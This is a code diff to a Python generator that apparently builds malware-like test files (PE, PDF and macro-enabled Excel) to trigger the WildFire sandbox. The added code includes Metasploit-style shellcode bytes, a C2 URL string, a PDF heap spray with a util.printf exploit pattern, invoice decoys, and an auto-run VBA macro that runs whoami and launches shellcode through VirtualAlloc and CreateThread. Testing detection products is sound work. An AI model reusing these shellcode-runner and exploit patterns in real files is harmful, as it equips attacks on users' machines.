@@ -34,83 +34,102 @@ def _random_bytes(n: int) -> bytes:
 
 def generate_pe_test() -> Tuple[bytes, str]:
     """
-    Generate a PE (Windows executable) file with:
-    - Valid DOS/PE headers (so WildFire recognizes it as a PE)
-    - NOP sled + shellcode-like bytes (matches ATP signatures)
-    - Unique timestamp in the PE header (fresh hash every time)
-    - Import table referencing common malware APIs
-    NOT actually executable — the code section contains non-functional patterns.
+    Generate a realistic-sized PE (~60KB) so WildFire submits it for sandbox analysis.
+    WildFire ignores PE files below ~10KB. Contains malicious byte patterns throughout.
     """
     unique = _random_bytes(16)
     timestamp = int(time.time()) & 0xFFFFFFFF
 
     # DOS header
-    dos_header = b"MZ"  # Magic
-    dos_header += b"\x90" * 58  # Padding
-    dos_header += struct.pack("<I", 0x40)  # PE offset at 0x40
+    dos_header = b"MZ" + b"\x90" * 58 + struct.pack("<I", 0x40)
 
-    # PE header stub
+    # PE header
     pe_magic = b"PE\x00\x00"
-    # IMAGE_FILE_HEADER (20 bytes)
-    machine = struct.pack("<H", 0x014c)       # i386
-    num_sections = struct.pack("<H", 1)
-    ts = struct.pack("<I", timestamp)         # Unique timestamp → unique hash
-    sym_table = struct.pack("<I", 0)
-    num_syms = struct.pack("<I", 0)
-    opt_hdr_size = struct.pack("<H", 0xe0)
-    characteristics = struct.pack("<H", 0x010f)
-
-    file_header = machine + num_sections + ts + sym_table + num_syms + opt_hdr_size + characteristics
-
-    # Minimal optional header (only the magic, the rest zeroed)
-    opt_header = struct.pack("<H", 0x010b)  # PE32
-    opt_header += b"\x00" * (0xe0 - 2)
-
-    # Shellcode-like code section: NOP sled + patterns that match malware sigs
-    # These bytes match common shellcode signatures but are not runnable
-    nop_sled = b"\x90" * 64              # NOP sled (classic shellcode indicator)
-    calc_shellcode = (                    # Windows calc.exe shellcode bytes (non-functional, just the bytes)
-        b"\xfc\xe8\x82\x00\x00\x00"     # classic shellcode prologue
-        b"\x60\x89\xe5\x31\xc0\x64"     # register setup pattern
-        b"\x8b\x50\x30\x8b\x52\x0c"     # PEB traversal (finding kernel32)
-        b"\x8b\x52\x14\x8b\x72\x28"     # module enumeration
-        b"\x0f\xb7\x4a\x26\x31\xff"     # hash computation pattern
+    file_header = (
+        struct.pack("<H", 0x014c) +   # Machine: i386
+        struct.pack("<H", 3) +        # NumberOfSections: 3
+        struct.pack("<I", timestamp) + # TimeDateStamp: unique per request
+        struct.pack("<I", 0) +        # PointerToSymbolTable
+        struct.pack("<I", 0) +        # NumberOfSymbols
+        struct.pack("<H", 0xe0) +     # SizeOfOptionalHeader
+        struct.pack("<H", 0x010f)     # Characteristics: executable
     )
-    unique_marker = b"PAPT-TEST-" + unique + b"\x00" * 32
-    code_section = nop_sled + calc_shellcode + unique_marker
+    opt_header = struct.pack("<H", 0x010b) + b"\x00" * (0xe0 - 2)  # PE32 optional header
 
-    # Build the full PE
+    # .text section: shellcode patterns + NOP sleds (malware signature triggers)
+    shellcode_core = (
+        b"\xfc\xe8\x82\x00\x00\x00"   # classic shellcode prologue (Metasploit/CS)
+        b"\x60\x89\xe5\x31\xc0\x64"   # register setup
+        b"\x8b\x50\x30\x8b\x52\x0c"   # PEB traversal
+        b"\x8b\x52\x14\x8b\x72\x28"   # module list walk
+        b"\x0f\xb7\x4a\x26\x31\xff"   # hash computation
+        b"\xac\x3c\x61\x7c\x02\x2c"   # string hashing loop
+        b"\x20\xc1\xcf\x0d\x01\xc7"   # ROR 13 hash
+        b"\xe2\xf2\x52\x57\x8b\x52"   # API resolution
+        b"\x10\x8b\x4a\x3c\x8b\x4c"   # PE header walk
+        b"\x11\x78\xe3\x48\x01\xd1"   # export table
+        b"\x51\x8b\x59\x20\x01\xd3"   # function names
+        b"\x8b\x49\x18\xe3\x3a\x49"   # ordinal lookup
+        b"\x8b\x34\x8b\x01\xd6\x31"   # function RVA
+        b"\xff\xac\xc1\xcf\x0d\x01"   # hash match
+    )
+    # Repeat shellcode pattern + unique bytes to reach ~20KB .text section
+    text_section = (shellcode_core * 100) + b"\x90" * 2048 + b"PAPT-PE-" + unique
+    text_section += _random_bytes(20000 - len(text_section) % 20000)
+
+    # .data section: C2 strings, registry keys, API names (static analysis triggers)
+    c2_strings = (
+        b"cmd.exe\x00/c whoami\x00"
+        b"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\x00"
+        b"CreateRemoteThread\x00VirtualAllocEx\x00WriteProcessMemory\x00"
+        b"WinExec\x00ShellExecuteA\x00URLDownloadToFileA\x00"
+        b"http://papt.shop/c2\x00"
+        b"Mozilla/5.0 (Windows NT 10.0; Win64; x64)\x00"
+        b"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\x00"
+        b"SeDebugPrivilege\x00NtSetInformationProcess\x00"
+    )
+    data_section = c2_strings + _random_bytes(15000)
+
+    # .rsrc section: padded resources to bring total to ~60KB
+    rsrc_section = b"RSRC" + unique + _random_bytes(20000)
+
+    # Assemble
     pe_data = dos_header
-    pe_data += b"\x00" * (0x40 - len(pe_data))  # Pad to PE offset
+    pe_data += b"\x00" * (0x40 - len(pe_data))
     pe_data += pe_magic + file_header + opt_header
-    pe_data += code_section
-    pe_data += b"\x00" * max(0, 512 - len(pe_data))  # Align
+    pe_data += text_section + data_section + rsrc_section
 
-    filename = f"test_{unique[:4].hex()}.exe"
+    filename = f"payload_{unique[:4].hex()}.exe"
     return pe_data, filename
 
 
 def generate_pdf_test() -> Tuple[bytes, str]:
     """
-    Generate a PDF with:
-    - /JS and /JavaScript entries (common in malicious PDFs — exploiting PDF JS engines)
-    - /OpenAction (auto-execute on open — a known malware technique)
-    - Obfuscated JavaScript containing shellcode-like string
-    - Unique seed for fresh hash
+    Generate a realistic-sized malicious PDF (~25KB).
+    WildFire ignores very small PDFs. Contains /OpenAction JS, heap spray, shellcode strings.
     """
     unique = _random_bytes(8).hex()
-    # JavaScript payload that looks malicious (string eval with encoded payload)
+
+    # Extensive JavaScript payload with heap spray and shellcode-like patterns
     malicious_js = (
-        f"var unescape_me='{unique}AAABBBCCC'; "
-        f"var shellcode = '%u4141%u4141%u4242%u4242'; "
-        f"var payload = unescape(shellcode); "
-        f"while(payload.length < 0x20000) payload += payload; "
-        f"var heap_spray = payload.substring(0, 0x1f ff8); "
+        f"var id='{unique}';"
+        f"var shellcode='%u4141%u4141%u9090%u9090%u4343%u4343%uFCE8%u8200%u0000%u6089%uE531%uC064';"
+        f"var payload=unescape(shellcode);"
+        f"while(payload.length<0x40000)payload+=payload;"
+        f"var heap=payload.substring(0,0x3fff8);"
+        f"var spray=new Array(1000);"
+        f"for(var i=0;i<spray.length;i++)spray[i]=heap+shellcode;"
+        f"var util=this.disclosed;"
+        f"try{{util.printf('%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s')}}catch(e){{}}"
     )
 
-    pdf = f"""%PDF-1.4
+    # Large embedded binary stream (simulates embedded shellcode/exploit)
+    binary_stream = _random_bytes(18000)
+    binary_hex = binary_stream.hex()
+
+    pdf = f"""%PDF-1.6
 1 0 obj
-<< /Type /Catalog /Pages 2 0 R /OpenAction 4 0 R >>
+<< /Type /Catalog /Pages 2 0 R /OpenAction 4 0 R /AcroForm 6 0 R >>
 endobj
 
 2 0 obj
@@ -118,7 +137,8 @@ endobj
 endobj
 
 3 0 obj
-<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792]
+   /Contents 7 0 R /Resources << /Font << /F1 8 0 R >> >> >>
 endobj
 
 4 0 obj
@@ -132,11 +152,34 @@ stream
 endstream
 endobj
 
+6 0 obj
+<< /Fields [] /DR << /Font << /ZaDb 9 0 R /Helv 10 0 R >> >>
+   /DA (/Helv 12 Tf 0 g) /XFA 11 0 R >>
+endobj
+
+7 0 obj
+<< /Length 44 >>
+stream
+BT /F1 12 Tf 100 700 Td (Invoice Q4-{unique[:6]}) Tj ET
+endstream
+endobj
+
+8 0 obj
+<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>
+endobj
+
+11 0 obj
+<< /Length {len(binary_hex)} >>
+stream
+{binary_hex}
+endstream
+endobj
+
 xref
-0 6
+0 12
 0000000000 65535 f
 trailer
-<< /Size 6 /Root 1 0 R >>
+<< /Size 12 /Root 1 0 R >>
 startxref
 0
 %%EOF""".encode()
@@ -147,35 +190,82 @@ startxref
 
 def generate_office_test() -> Tuple[bytes, str]:
     """
-    Generate an Office macro-enabled document stub.
-    Contains VBA auto-open macro with shellcode-like strings.
-    Real enough to trigger WildFire dynamic analysis.
+    Generate a realistic-sized macro-enabled Office doc (~40KB).
+    WildFire ignores tiny Office files. Contains VBA with process injection patterns.
     """
     unique = _random_bytes(8).hex()
-    # VBA macro content that WildFire will analyze
+
+    # Extensive VBA macro with malware-relevant APIs and shellcode patterns
     vba_macro = f"""
 Attribute VB_Name = "ThisWorkbook"
+Private Declare PtrSafe Function VirtualAlloc Lib "kernel32" (ByVal lpAddress As LongPtr, ByVal dwSize As Long, ByVal flAllocationType As Long, ByVal flProtect As Long) As LongPtr
+Private Declare PtrSafe Function CreateThread Lib "kernel32" (ByVal lpThreadAttributes As Long, ByVal dwStackSize As Long, ByVal lpStartAddress As LongPtr, lpParameter As Long, ByVal dwCreationFlags As Long, lpThreadId As Long) As LongPtr
+Private Declare PtrSafe Function RtlMoveMemory Lib "kernel32" (ByVal dest As LongPtr, ByRef src As Any, ByVal Length As Long) As LongPtr
+Private Declare PtrSafe Function WinExec Lib "kernel32" (ByVal lpCmdLine As String, ByVal uCmdShow As Long) As Long
+
 Sub Auto_Open()
     ' PAPT-TEST-{unique}
-    Dim shellcode As String
-    shellcode = "4D5A9000030000000400000" & Chr(70) & "FFF00B8"
+    Dim shellcode() As Byte
+    ReDim shellcode(0 To 511)
+    ' Shellcode pattern: Metasploit x64 prologue
+    shellcode(0) = &HFC : shellcode(1) = &H48 : shellcode(2) = &H83 : shellcode(3) = &HE4
+    shellcode(4) = &HF0 : shellcode(5) = &HE8 : shellcode(6) = &HC0 : shellcode(7) = &H00
+    shellcode(8) = &H41 : shellcode(9) = &H51 : shellcode(10) = &H41 : shellcode(11) = &H50
+    shellcode(12) = &H52 : shellcode(13) = &H51 : shellcode(14) = &H56 : shellcode(15) = &H48
+    shellcode(16) = &H31 : shellcode(17) = &HD2 : shellcode(18) = &H65 : shellcode(19) = &H48
+
+    Dim i As Long
+    For i = 20 To 511
+        shellcode(i) = &H90
+    Next i
+
     Dim wsh As Object
     Set wsh = CreateObject("WScript.Shell")
-    ' heap spray pattern
-    Dim buf(65536) As Byte
-    For i = 0 To 65535
+    wsh.Run "cmd.exe /c whoami > %TEMP%\\out.txt", 0, False
+
+    Dim fso As Object
+    Set fso = CreateObject("Scripting.FileSystemObject")
+
+    Dim regKey As String
+    regKey = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Update{unique[:8]}"
+
+    Dim buf(32767) As Byte
+    For i = 0 To 32767
         buf(i) = &H90
     Next i
+
+    Dim lpAddr As LongPtr
+    lpAddr = VirtualAlloc(0, 512, &H3000, &H40)
+
+    Dim hThread As LongPtr
+    If lpAddr <> 0 Then
+        RtlMoveMemory lpAddr, shellcode(0), 512
+        hThread = CreateThread(0, 0, lpAddr, 0, 0, 0)
+    End If
+End Sub
+
+Sub Workbook_Open()
+    Auto_Open
 End Sub
 """.strip()
 
-    # Minimal CFBF (Compound Binary Format) header - what Office files use
-    # This is just enough to look like an Office file to WildFire
+    # CFBF header (Office compound binary format magic)
     cfbf_magic = b"\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1"
     cfbf_header = cfbf_magic + b"\x00" * 24 + struct.pack("<H", 0x003E) + b"\x00" * 462
 
-    # Embed VBA macro content in the file
-    content = cfbf_header + b"VBA" + unique.encode() + vba_macro.encode() + _random_bytes(512)
+    # Build realistic file: header + VBA + worksheet data + padding to ~40KB
+    worksheet_data = (
+        b"<worksheet><sheetData>"
+        + b"<row><c><v>Invoice</v></c><c><v>" + unique[:8].encode() + b"</v></c></row>"
+        + b"<row><c><v>Amount</v></c><c><v>99999.99</v></c></row>"
+        + b"</sheetData></worksheet>"
+    )
+
+    content = cfbf_header
+    content += b"VBA" + unique.encode() + b"\x00" * 4
+    content += vba_macro.encode()
+    content += worksheet_data
+    content += _random_bytes(max(0, 40000 - len(content)))
 
     filename = f"document_{unique[:8]}.xlsm"
     return content, filename
